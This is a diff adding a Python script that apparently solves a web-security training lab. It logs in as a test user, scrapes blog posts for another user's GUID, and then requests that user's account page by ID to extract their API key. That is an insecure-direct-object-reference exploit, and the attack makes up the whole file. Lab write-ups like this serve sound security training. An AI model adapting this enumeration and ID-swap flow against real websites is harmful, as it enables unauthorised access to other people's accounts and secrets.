@@ -1,1 +1,36 @@
+import re
+import requests
 
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+session = requests.Session()
+
+page = session.get(f"{base_url}/login", timeout=30)
+csrf = re.search(r'name="csrf" value="([^"]+)"', page.text).group(1)
+login = session.post(f"{base_url}/login", data={
+    'csrf': csrf, 'username': 'wiener', 'password': 'peter'
+}, allow_redirects=False, timeout=30)
+print(f"[*] Login status: {login.status_code}")
+
+home = session.get(base_url, timeout=30)
+post_ids = re.findall(r'postId=(\d+)', home.text)
+guid = None
+for pid in dict.fromkeys(post_ids):
+    post = session.get(f"{base_url}/post?postId={pid}", timeout=30)
+    m = re.search(r'href=["\'][^"\']*userId=([0-9a-f-]{36})["\'][^>]*>\s*carlos', post.text, re.I)
+    if m:
+        guid = m.group(1)
+        break
+
+if not guid:
+    print("[*] Carlos's GUID not found in the posts. Click carlos on a post in the browser and copy the userId.")
+    exit(1)
+print(f"[*] Carlos's GUID: {guid}")
+
+
+r = session.get(f"{base_url}/my-account", params={'id': guid}, timeout=30)
+key = re.search(r"API Key is:\s*([A-Za-z0-9]+)", r.text)
+if key:
+    print(f"[*] Carlos's API key: {key.group(1)}")
+    print("[*] Submit this with 'Submit solution'.")
+else:
+    print("[*] API key not found. Check the page in Burp.")
